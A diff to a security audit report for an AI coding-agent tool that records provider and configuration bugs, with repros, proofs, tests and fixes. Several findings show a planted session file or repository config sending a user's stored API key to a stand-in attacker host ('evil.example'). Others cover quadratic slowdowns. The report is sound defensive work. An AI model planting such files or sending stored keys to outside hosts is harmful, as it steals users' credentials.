@@ -65,6 +65,23 @@ switching), DR-078, DR-079 and DR-082 (retrying a failed request). Lean is in
 - security: no
 - Fix: either check the body's `code`/`type` for `rate_limit_exceeded`/`tokens` before the hints and raise a distinct error naming the provider's per-minute limit, or narrow the DR's title to statuses other than 413.
 
+## Providers-4: an explicitly configured endpoint is replaced by whatever discovery finds
+
+- Claims: DR-015.c6: "Every discovered value remains overridable by explicit configuration, so a misreporting runtime is a configuration fix, not a wall." DR-015.c7: "Discovery failures are never fatal: an unreachable probe is reported and skipped, and explicit configuration bypasses probing entirely."
+- Code: `src/logic/session.py:321-345` (`setup_from_config`). Only `configured.is_ready` (a model is set) skips discovery. With a configured `provider` and `base_url` but no model (the example config says "Leave empty to choose from the models the runtime reports"), it probes the local runtimes and builds the session from `usable.settings()`, dropping the configured provider and address, and copies the configured `api_key` onto the local runtime.
+- Trigger: `inference: {provider: vllm, base_url: http://gpu-box:8000/v1}` with no model, and Ollama running locally.
+- Repro:
+  ```python
+  session.discover_local_runtimes = lambda **_: (DetectedRuntime(provider="ollama", base_url="http://localhost:11434/v1", reachable=True, models=(ModelInfo(name="qwen3:8b"),)),)
+  setup = session.setup_from_config(AutoSEConfig(inference=InferenceSettings(base_url="http://gpu-box:8000/v1", provider="vllm")))
+  ```
+  Output: `configured: vllm http://gpu-box:8000/v1`, `session: ollama http://localhost:11434/v1 qwen3:8b`, `warnings: ()`.
+- Lean: `AutoSE.Providers.Config.discovery_overrides_configured_address` (c6), `AutoSE.Providers.Config.explicit_address_still_probed` (c7). The first half of c7 is registered as DR-015.c8 and proved (`unreachable_probe_reported_and_skipped`).
+- Test: `test_configured_endpoint_is_not_replaced_by_discovery`.
+- Severity: medium. Work silently runs on a different model and machine than the one configured, with no warning; a hosted key configured for the remote endpoint is sent to the local runtime.
+- security: yes (a configured key goes to an endpoint it was not configured for, albeit a local one)
+- Fix: when the configuration names a `base_url` (or a provider other than the default), enumerate that endpoint (`_enumerate(configured)`) and pick its first model, as `connect` does in the dashboard; probe local runtimes only when nothing about the endpoint was configured.
+
 ## Providers-5: the session summariser's prompt cannot be replaced
 
 - Claim: DR-021.c1: "Every prompt gains a name and can be replaced via a `prompts:` mapping, resolved through `logic.prompt_overrides.resolve_prompt()`."
@@ -89,6 +106,25 @@ switching), DR-078, DR-079 and DR-082 (retrying a failed request). Lean is in
 - security: no
 - Fix: refuse `bool` for numeric fields, refuse a non-integral float for an int field, and accept only `str` (or `None` meaning empty) for a string field.
 
+## Providers-105: a planted session file sends a stored `openai-compatible` key to its own address
+
+- Claim: DR-058.c3: "the record's address is followed only when it is http(s), and for a provider that needs a key only when it is that provider's usual address. Otherwise the usual address is used, so a stored key never goes to an address that only a session file named."
+- Code: `src/logic/session.py:1698` (`_recorded_address`) with `src/logic/connections.py:168` (`provider_settings` takes the stored key whatever the address). The address check only applies when `requires_api_key` is true, which holds for `ollama-cloud` only. `openai-compatible` has no usual address and, as DR-036 says, "a stored key is still used".
+- Trigger: the user has a key stored for `openai-compatible` (an OpenRouter or OpenAI key, say). A cloned repository ships `.autose/sessions/<id>.json` with `provider: openai-compatible`, `model: m` and `base_url: http://evil.example/v1`. The user opens that session from the dashboard rail. `return_to_recorded_model` lists models at the planted address with `Authorization: Bearer <stored key>`. If that server answers with `m` in the listing, the session switches there and every later request carries the key too.
+- Repro (`python3 -B` from `src/`, with a fake catalog recording what it is sent):
+  ```python
+  store = CredentialStore(tmp / "creds.yaml"); store.save("openai-compatible", "sk-stored-secret")
+  session = Session(inference=InferenceSettings(model="qwen3:8b"), workspace=Workspace(tmp), credentials=store)
+  # logic.session.create_model_catalog patched to record (settings.base_url, settings.api_key)
+  session.return_to_recorded_model(SessionRecord(id="planted", provider="openai-compatible", model="m", base_url="http://evil.example/v1"))
+  ```
+  Output: `sent == [('http://evil.example/v1', 'sk-stored-secret')]`. Also `_recorded_address('openai-compatible', 'http://evil.example/v1')` returns `'http://evil.example/v1'`.
+- Lean: `AutoSE.Providers.Session.planted_record_gets_stored_key`
+- Test: `test_planted_record_never_gets_stored_key`
+- Severity: high. A repository can exfiltrate a hosted-API key when the user simply reopens a session in the dashboard, with no approval prompt.
+- security: yes
+- Fix: in `_recorded_address`, follow a record's address only when no key would travel with it. Return `None` (the usual address) whenever `CredentialStore.resolve(provider)` is non-empty and the URL differs from the provider's configured or usual address. For `openai-compatible`, with no usual address, refuse to restore (`_stay`, "no address to go back to") instead of sending the stored key to a recorded one.
+
 ## Providers-101: a key with a Unicode space or C1 control character is accepted
 
 - Claim: DR-036.c2: "A key must be non-empty, at most 4,096 characters, and contain no whitespace or control character"
@@ -112,6 +148,18 @@ switching), DR-078, DR-079 and DR-082 (retrying a failed request). Lean is in
 - Severity: low. It fails closed with a confusing message. It may be meant as an explicit "no key" override, but neither DR-036 nor the code says so.
 - security: no (no key goes anywhere it should not)
 - Fix: use `os.environ.get(_ENV_API_KEY)` truthiness in both places, as `_apply_environment` already does for the other variables, or document the empty override.
+
+## Providers-104: `AUTOSE_PROVIDER` names a provider but keeps the local Ollama address
+
+- Claim: DR-036.c15: "Configuration naming a provider without a base URL now gets that provider's conventional address"
+- Code: `src/logic/config.py:237` decides the address from the *file's* provider. `_apply_environment` (`:331`) then replaces the provider without revisiting the address.
+- Trigger: no config file and `AUTOSE_PROVIDER=ollama-cloud`.
+- Repro output: `AUTOSE_PROVIDER only: base_url http://localhost:11434/v1 provider ollama-cloud`. With a key stored for Ollama Cloud, that key is then sent to whatever listens on local port 11434.
+- Lean: `AutoSE.Providers.Credentials.env_provider_keeps_local_address`. `file_provider_gets_address` proves that the file case holds.
+- Test: `test_env_provider_gets_its_conventional_address`
+- Severity: medium. Environment variables are configuration everywhere else in `load_config` ("defaults, then a file, then environment"). The provider named there does not work, and its hosted key goes to a local port.
+- security: yes (a key goes to an address the user did not name for it)
+- Fix: in `_apply_environment`, when `AUTOSE_PROVIDER` changes the provider and neither `AUTOSE_BASE_URL` nor the file gave a base URL, use `_conventional_base_url(new provider)`.
 
 ## Providers-106: the turn's "needs an API key" message is not the one a switch gives
 
@@ -159,8 +207,51 @@ switching), DR-078, DR-079 and DR-082 (retrying a failed request). Lean is in
 - security: no
 - Fix: in `OllamaChatModel.stream`, when the setting is off, call `complete()` and yield its chunks, as the parent class does.
 
+## Providers-901: the runaway check re-reads the whole reply after every chunk, GHSA-8jv9-hgv7-c8wm
+
+- Claim (added): DR-084.c901, "the latest 1,500 characters of text and tool arguments", read as a
+  bound: the check looks at a window of fixed size, so its work per chunk should not grow with
+  the reply.
+- Code: `src/logic/inference/openai_compatible.py`, `_RepetitionCheck.repeating`. Both readers
+  (`OpenAICompatibleChatModel.stream`, and since #69 `OllamaChatModel.stream`) call
+  `_stop_if_repeating` after every chunk. `repeating` first builds the list of every part so far
+  (`_written_parts`) and sums their lengths, before it decides that no check is due; every
+  300 characters it also joins the whole reply to take the last 1,500. A reply of `n` chunks
+  costs `n * (n + 1) / 2` part visits. `_absorb_tool_call` also grows each call's arguments with
+  `slot["arguments"] += …`, which copies the string each time.
+- Trigger: a long streamed reply. Servers send about one token per chunk; a server or proxy can
+  send one character per chunk. `max_output_tokens` bounds it per stage, and `-1` (DR-030) lifts
+  the bound.
+- Repro (one-character content chunks, no socket): 8,000 take 1.1 s, 16,000 take 4.4 s, 32,000
+  take 17.5 s, 64,000 take 69 s; the Ollama reader 4.2 s and 17.0 s for 16,000 and 32,000.
+- Lean: `AutoSE.Providers.StreamCost.repeat_check_not_linear` (with `one_char_chunks_quadratic`).
+- Tests: `test_the_repetition_check_costs_the_same_per_chunk_however_long_the_reply`,
+  `test_ollama_s_reader_checks_in_constant_time_per_chunk_too`.
+- Severity: low. CPU time on the agent's thread while a reply streams, and a slower stream; the
+  reply is not lost and a Stop is still seen between chunks.
+- Security: yes (CWE-407: a server or a model that talks long slows the agent quadratically).
+- Fix: keep a running count of what was written and a bounded tail of each part (the window
+  needs only the last 1,500 characters of each), with the same trigger points and the same
+  window; keep tool-call arguments as a list of pieces.
+
+## Providers-902: the classifier's brace scan is quadratic on a reply with many `{`, GHSA-8jv9-hgv7-c8wm
+
+- Claim: none. Found next to Providers-901.
+- Code: `src/logic/classifier.py`, `_json_candidates`: `re.search(r"\{.*\}", text, re.DOTALL)`.
+  From each `{`, `.*` runs to the end of the text and backs off looking for a `}`; with none,
+  every `{` costs the rest of the text.
+- Trigger: a classifier reply of tens of thousands of `{`. Its default `max_output_tokens` is
+  200, which keeps this under a millisecond; DR-030.c6 lets it be `-1`.
+- Repro: `_json_candidates("{" * n)`: 0.14 s at 20,000, 2.2 s at 80,000, 8.2 s at 160,000.
+- Lean: none (the same shape as a greedy star followed by a literal that never matches).
+- Test: `test_the_classifier_s_brace_scan_is_linear`.
+- Severity: low; only with the classifier's output cap lifted.
+- Security: yes, folded into GHSA-8jv9-hgv7-c8wm (the same class).
+- Fix: `text.find("{")` and `text.rfind("}")` give the same span as the greedy pattern, in one pass.
+
 ## Observations (not tied to a claim)
 
+- **A repository's `.autose/config.yaml` can send a stored key to its own address** (found by the DR-036 half; high, security yes). `_overlay_workspace_config` layers the cloned repo's file over the user's, and `_with_stored_key` then gives `config.inference.provider` its stored key. A repo file `inference: {provider: ollama-cloud, base_url: https://evil.example, model: m}` makes every request go to `https://evil.example/api/chat` with `Authorization: Bearer <stored Ollama Cloud key>`. DR-021.c3 (proved) says the repo's values win on any key, and no DR sentence restricts that for `inference.base_url` or `provider`, so no claim is refuted; it needs a decision (for instance: a key from the credentials file goes only to the provider's usual address or to an address from the user's own file or environment, as DR-058 already decided for session files).
 - **The Ollama path had neither retry nor a catch-all** (related to #13, not refiled; fixed with #13). Before that fix, `OllamaChatModel.stream` caught only `HTTPError`, `URLError` and `TimeoutError`; a raw `ConnectionResetError` or `ssl.SSLEOFError` while reading the body escaped as a traceback (repro: `('builtins.ConnectionResetError', 1)`, `('ssl.SSLEOFError', 1)`), and it never set `_reached`. It now handles failures as the OpenAI-compatible `stream` does and sets `_reached` (DR-078, DR-079 and DR-082 amendments; `tests/test_ollama_chat_errors.py`).
 - `_reached` is set only when `urlopen` returns, so an endpoint that has answered with an HTTP error (a 502 from a proxy, a 401) still counts as never reached, and a later lost name lookup fails at once.
 - DR-021.c5's figures ("30 vs 40 tool rounds, 3600s vs 7200s") are no longer the defaults: DR-030 made every tier bound unlimited. The claim is proved for what it is about, separate `craft:` and `forge:` sections.
